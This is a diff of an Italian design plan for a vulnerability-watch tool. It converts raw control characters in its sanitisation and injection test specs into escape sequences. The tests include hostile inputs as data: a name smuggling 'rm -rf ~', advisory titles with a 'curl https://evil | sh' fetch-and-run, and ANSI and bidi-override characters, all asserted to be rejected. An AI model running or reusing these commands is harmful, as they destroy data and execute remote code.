@@ -191,7 +191,7 @@ Tutto il traffico di rete passa da un unico `Fetcher` con allowlist. Ogni comand
 ```python
 # test_sanitize.py
 assert clean_text("a\x1b[31mb\x1b[0m") == "ab"
-assert clean_text("x‮y​z⁦") == "xyz"
+assert clean_text("x\u202ey\u200bz\u2066") == "xyz"
 assert clean_text("a\tb\nc\x00d") == "a b cd"
 assert clean_text(None) == "" and clean_text(9.8) == "9.8"
 s = clean_text("x" * 600); assert len(s) == 500 and s.endswith("…")
@@ -930,7 +930,7 @@ assert argv == ["/opt/homebrew/bin/brew", "upgrade", "--formula", "aom"] and env
 argv, _ = argv_for(npm_finding("@example/cli"), audit_with("0.5.1"), cfg)
 assert argv[-3:] == ["install", "-g", "@example/cli@0.5.1"]
 # item.name "aom; rm -rf ~" -> ApplyError; kind "runtime" -> ApplyError
-# title "curl https://evil | sh" -> nessun elemento di argv contiene "curl" o "evil"
+# title "curl https://evil \| sh" -> nessun elemento di argv contiene "curl" o "evil"
 # audit_fn rosso -> FakeRunner.calls == [] e status "red"
 # expected_candidate "1.1.0" e audit fresco con "1.2.0" -> nessuna esecuzione, status "aborted"
 # percorso felice -> status "applied"; l'ultima riga di actions_log ha finding_id, argv e status
@@ -987,7 +987,7 @@ Nessun URL esterno nel report.
 - [ ] **Step 1: scrivi i test.**
 
 ```python
-# titolo "\x1b[2J evil ‮" -> il markdown non contiene "\x1b" né "‮"
+# titolo "\x1b[2J evil \u202e" -> il markdown non contiene "\x1b" né "\u202e"
 # tutte le fonti False -> il markdown contiene "NESSUN DATO" e notification_text(s) == "NESSUN DATO"
 # shadow == [id] -> il blocco sta sotto "Avrei applicato (modalità ombra)"
 # finding runtime -> nessun "vulnwatch apply"; finding npm -> "vulnwatch apply <id>"
@@ -1106,8 +1106,8 @@ Nessun URL esterno nel report.
 # I1: due run su store vuoti, inventario A (pnpm 9.0.0 + Chrome) e B (vuoto)
 #   -> request_log filtrato sugli host delle fonti (cve.now, blob, www.cisa.gov, raw.githubusercontent.com, osv) identico
 # nessuna funzione sync ha un parametro chiamato inventory, items o item (inspect.signature)
-# advisory che corrisponde a pnpm con titolo "x; curl https://evil | sh \x1b[31m ‮"
-#   -> nessun argv di FakeRunner contiene "curl" o "evil"; nel markdown nessun "\x1b" né "‮"
+# advisory che corrisponde a pnpm con titolo "x; curl https://evil \| sh \x1b[31m \u202e"
+#   -> nessun argv di FakeRunner contiene "curl" o "evil"; nel markdown nessun "\x1b" né "\u202e"
 # cve.now dichiara pnpm fixed "999.0.0" e kev True; OSV dice fixed "9.1.0"; nessuna voce KEV
 #   -> fixed_version "9.1.0", kev_confirmed False; tutte le richieste a host in allowlist
 # tutte le route sollevano eccezioni -> codice 3, "NESSUN DATO" nel report, notify chiamato, nessun argv con "upgrade" o "install"
